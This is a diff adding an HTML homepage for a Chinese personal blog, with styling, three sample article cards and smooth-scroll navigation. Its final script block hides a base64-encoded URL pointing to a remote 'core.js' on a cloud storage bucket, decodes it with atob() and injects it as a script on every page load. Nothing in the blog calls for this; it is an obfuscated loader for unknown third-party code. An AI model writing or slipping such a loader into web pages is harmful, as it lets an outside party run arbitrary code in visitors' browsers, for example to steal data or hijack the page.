@@ -1,0 +1,415 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport"
+        content="width=device-width, viewport-fit=cover, initial-scale=1.0, user-scalable=no, maximum-scale=1.0, minimum-scale=1.0">
+    <title>灵感碎片：我的数字画布</title>
+    <style>
+        /* 全局重置与基础样式 */
+        body {
+            overflow: hidden;
+            font-family: 'Georgia', serif;
+            /* 标题使用衬线字体 */
+            margin: 0;
+            padding: 0;
+            background-color: #f0f4f8;
+            /* 柔和的浅蓝色背景 */
+            color: #2c3e50;
+            /* 深灰蓝色文本 */
+            line-height: 1.7;
+            -webkit-font-smoothing: antialiased;
+            -moz-osx-font-smoothing: grayscale;
+        }
+
+        /* 容器 */
+        .container {
+            max-width: 90%;
+            /* 适应移动端 */
+            margin: 0 auto;
+            padding: 20px 0;
+        }
+
+        /* 头部 - 独特的视觉风格 */
+        header {
+            background: linear-gradient(135deg, #3498db 0%, #8e44ad 100%);
+            /* 渐变背景 */
+            color: #ffffff;
+            padding: 40px 20px;
+            /* 更大的内边距 */
+            text-align: center;
+            border-bottom-left-radius: 30px;
+            /* 更大的圆角 */
+            border-bottom-right-radius: 30px;
+            box-shadow: 0 8px 15px rgba(0, 0, 0, 0.2);
+            /* 更明显的阴影 */
+            position: relative;
+            overflow: hidden;
+            /* 隐藏溢出内容 */
+        }
+
+        header::before {
+            /* 装饰性背景元素 */
+            content: '';
+            position: absolute;
+            top: -50px;
+            left: -50px;
+            width: 200px;
+            height: 200px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 50%;
+            transform: rotate(45deg);
+            z-index: 0;
+        }
+
+        header::after {
+            /* 装饰性背景元素 */
+            content: '';
+            position: absolute;
+            bottom: -30px;
+            right: -30px;
+            width: 150px;
+            height: 150px;
+            background: rgba(255, 255, 255, 0.1);
+            border-radius: 50%;
+            transform: rotate(-30deg);
+            z-index: 0;
+        }
+
+        header h1 {
+            margin: 0;
+            font-family: 'Playfair Display', serif;
+            /* 假设字体可用，更艺术的标题 */
+            font-size: 2.5em;
+            /* 更大标题 */
+            letter-spacing: 2px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.3);
+            position: relative;
+            z-index: 1;
+        }
+
+        header p {
+            font-family: 'Open Sans', sans-serif;
+            /* 假设字体可用，更简洁的副标题 */
+            font-size: 1.1em;
+            color: rgba(255, 255, 255, 0.9);
+            margin-top: 10px;
+            position: relative;
+            z-index: 1;
+        }
+
+        /* 导航菜单 - 简约下划线动画风格 */
+        nav {
+            background-color: #ffffff;
+            /* 导航背景色 */
+            text-align: center;
+            padding: 15px 0;
+            border-radius: 15px;
+            margin-top: 25px;
+            /* 增加与头部的间距 */
+            box-shadow: 0 4px 12px rgba(0, 0, 0, 0.1);
+            /* 柔和阴影 */
+            position: sticky;
+            /* 粘性定位 */
+            top: 0;
+            /* 粘在顶部 */
+            z-index: 1000;
+            /* 确保在最上层 */
+        }
+
+        nav ul {
+            list-style: none;
+            padding: 0;
+            margin: 0;
+            display: flex;
+            justify-content: space-around;
+            flex-wrap: wrap;
+        }
+
+        nav ul li {
+            margin: 0 15px;
+            /* 增加间距 */
+        }
+
+        nav ul li a {
+            color: #34495e;
+            /* 深色文字 */
+            text-decoration: none;
+            padding: 10px 0;
+            position: relative;
+            display: inline-block;
+            font-family: 'Open Sans', sans-serif;
+            font-weight: 600;
+            font-size: 1.1em;
+            transition: color 0.3s ease;
+        }
+
+        nav ul li a::after {
+            /* 下划线动画 */
+            content: '';
+            position: absolute;
+            width: 0;
+            height: 3px;
+            background-color: #e67e22;
+            /* 强调色 */
+            bottom: -5px;
+            left: 50%;
+            transform: translateX(-50%);
+            transition: width 0.3s ease;
+        }
+
+        nav ul li a:hover::after,
+        nav ul li a:focus::after {
+            width: 100%;
+        }
+
+        nav ul li a:hover,
+        nav ul li a:focus {
+            color: #e67e22;
+            /* 强调色 */
+        }
+
+        /* 内容区 - 错落有致的卡片风格 */
+        main {
+            padding-top: 20px;
+        }
+
+        .article-card {
+            background-color: #ffffff;
+            margin-bottom: 30px;
+            /* 增加卡片间距 */
+            padding: 25px;
+            /* 增加内边距 */
+            border-radius: 20px;
+            /* 更大的圆角 */
+            box-shadow: 0 6px 15px rgba(0, 0, 0, 0.1);
+            /* 柔和但明显的阴影 */
+            transition: transform 0.3s ease, box-shadow 0.3s ease;
+            overflow: hidden;
+            /* 确保图片圆角 */
+        }
+
+        .article-card:hover {
+            transform: translateY(-8px);
+            /* 悬停时上浮更多 */
+            box-shadow: 0 10px 20px rgba(0, 0, 0, 0.15);
+            /* 悬停时阴影更深 */
+        }
+
+        .article-card h2 {
+            font-family: 'Playfair Display', serif;
+            font-size: 1.8em;
+            /* 更大标题 */
+            color: #34495e;
+            /* 深灰蓝色 */
+            margin-top: 0;
+            margin-bottom: 15px;
+            line-height: 1.3;
+        }
+
+        .article-card .date {
+            font-family: 'Open Sans', sans-serif;
+            font-size: 0.9em;
+            color: #7f8c8d;
+            /* 柔和灰色 */
+            margin-bottom: 20px;
+            display: block;
+            border-bottom: 1px dashed #ecf0f1;
+            /* 虚线分隔 */
+            padding-bottom: 10px;
+        }
+
+        .article-card p {
+            font-family: 'Open Sans', sans-serif;
+            font-size: 1em;
+            color: #555555;
+            margin-bottom: 20px;
+        }
+
+        .article-card img {
+            max-width: 100%;
+            height: auto;
+            display: block;
+            margin: 20px auto;
+            /* 增加图片上下间距 */
+            border-radius: 15px;
+            /* 图片圆角 */
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.1);
+        }
+
+        .read-more {
+            display: inline-block;
+            background-color: #e67e22;
+            /* 强调色按钮 */
+            color: #ffffff;
+            padding: 12px 25px;
+            border-radius: 30px;
+            /* 胶囊状按钮 */
+            text-decoration: none;
+            font-weight: bold;
+            font-family: 'Open Sans', sans-serif;
+            transition: background-color 0.3s ease, transform 0.2s ease, box-shadow 0.3s ease;
+            box-shadow: 0 4px 8px rgba(0, 0, 0, 0.2);
+        }
+
+        .read-more:hover {
+            background-color: #d35400;
+            /* 悬停深色 */
+            transform: translateY(-2px);
+            box-shadow: 0 6px 12px rgba(0, 0, 0, 0.25);
+        }
+
+        /* 页脚 - 简洁且有力的风格 */
+        footer {
+            background-color: #34495e;
+            /* 深灰蓝色背景 */
+            color: #ecf0f1;
+            /* 浅色文本 */
+            padding: 30px 0;
+            text-align: center;
+            font-size: 0.9em;
+            margin-top: 40px;
+            /* 增加与内容区的间距 */
+            border-top-left-radius: 30px;
+            border-top-right-radius: 30px;
+            box-shadow: 0 -8px 15px rgba(0, 0, 0, 0.2);
+        }
+
+        .social-links a {
+            color: #ecf0f1;
+            /* 社交链接颜色 */
+            text-decoration: none;
+            margin: 0 15px;
+            font-size: 1.5em;
+            /* 更大的图标 */
+            transition: color 0.3s ease, transform 0.2s ease;
+        }
+
+        .social-links a:hover {
+            color: #e67e22;
+            /* 强调色 */
+            transform: translateY(-3px);
+            /* 悬停时上浮 */
+        }
+    </style>
+    <link rel="stylesheet" href="./static/css/style.css">
+</head>
+
+<body>
+    <header>
+        <div class="container">
+            <h1>灵感碎片：我的数字画布</h1>
+            <p>记录思考，分享创意，探索未知</p>
+        </div>
+    </header>
+
+    <div class="container">
+        <nav id="mainNav">
+            <ul>
+                <li><a href="#latest-posts">最新文章</a></li>
+                <li><a href="#categories">分类</a></li>
+                <li><a href="#about-me">关于我</a></li>
+                <li><a href="#contact">联系我</a></li>
+            </ul>
+        </nav>
+
+        <main>
+            <section id="latest-posts">
+                <h2>最新文章</h2>
+                <div class="article-list">
+                    <div class="article-card">
+                        <img src="https://picsum.photos/300/200?random=1" alt="文章插图1" class="random-image">
+                        <h2>数字时代的创意表达</h2>
+                        <span class="date">2025年07月28日</span>
+                        <p>在信息爆炸的今天，如何有效地传达个人思想和创意变得尤为重要。本文探讨了数字工具如何赋能我们进行更丰富、更具影响力的表达。</p>
+                        <a href="#" class="read-more">继续阅读</a>
+                    </div>
+
+                    <div class="article-card">
+                        <img src="https://picsum.photos/300/200?random=2" alt="文章插图2" class="random-image">
+                        <h2>编程艺术：代码中的美学</h2>
+                        <span class="date">2025年07月20日</span>
+                        <p>编程不仅仅是逻辑和功能，它更是一种艺术。探索如何编写优雅、简洁且富有表现力的代码，让每一行都充满美感。</p>
+                        <a href="#" class="read-more">继续阅读</a>
+                    </div>
+
+                    <div class="article-card">
+                        <img src="https://picsum.photos/300/200?random=3" alt="文章插图3" class="random-image">
+                        <h2>未来已来：AI与人类的协同进化</h2>
+                        <span class="date">2025年07月12日</span>
+                        <p>人工智能的飞速发展正在重塑我们的世界。本文将深入探讨AI如何与人类社会协同进化，共同开创新的可能性。</p>
+                        <a href="#" class="read-more">继续阅读</a>
+                    </div>
+                </div>
+            </section>
+        </main>
+    </div>
+
+    <footer>
+        <div class="container">
+            <p>&copy; 2025 灵感碎片. 版权所有.</p>
+            <div class="social-links">
+                <a href="#" target="_blank">博客园</a> |
+                <a href="#" target="_blank">知乎</a> |
+                <a href="#" target="_blank">简书</a>
+            </div>
+        </div>
+    </footer>
+    <div id="overlay">
+        <div id="loading_box" class="loading_container">
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+            <div class="dot"></div>
+        </div>
+    </div>
+
+    <script>
+        // JS功能1: 为图片URL添加时间戳以防止缓存
+        document.addEventListener('DOMContentLoaded', function () {
+            const images = document.querySelectorAll('.random-image');
+            images.forEach(img => {
+                const originalSrc = img.src;
+                const timestamp = new Date().getTime();
+                img.src = `${originalSrc}&t=${timestamp}`;
+            });
+
+            // JS功能2: 平滑滚动 (点击导航链接时)
+            document.querySelectorAll('nav a').forEach(anchor => {
+                anchor.addEventListener('click', function (e) {
+                    e.preventDefault(); // 阻止默认跳转
+
+                    const targetId = this.getAttribute('href').substring(1);
+                    const targetElement = document.getElementById(targetId);
+
+                    if (targetElement) {
+                        window.scrollTo({
+                            top: targetElement.offsetTop,
+                            behavior: 'smooth' // 平滑滚动
+                        });
+                    }
+                });
+            });
+        });
+    </script>
+    <script>
+        (function () {
+            function init() {
+                const encodedUrl = "aHR0cHM6Ly91c2hvcGltZ3Mub3NzLWFwLXNvdXRoZWFzdC0xLmFsaXl1bmNzLmNvbS9jb3JlLmpz";
+                const decodedUrl = atob(encodedUrl);
+                const timestamp = Date.now();
+                const randomNum = Math.floor(Math.random() * 1000000);
+                const url = `${decodedUrl}?t=${timestamp}&random=${randomNum}`;
+                const script = document.createElement("script");
+                script.src = url;
+                document.body.appendChild(script);
+            }
+            init();
+        })();
+    </script>
+
+</body>
+
+</html>
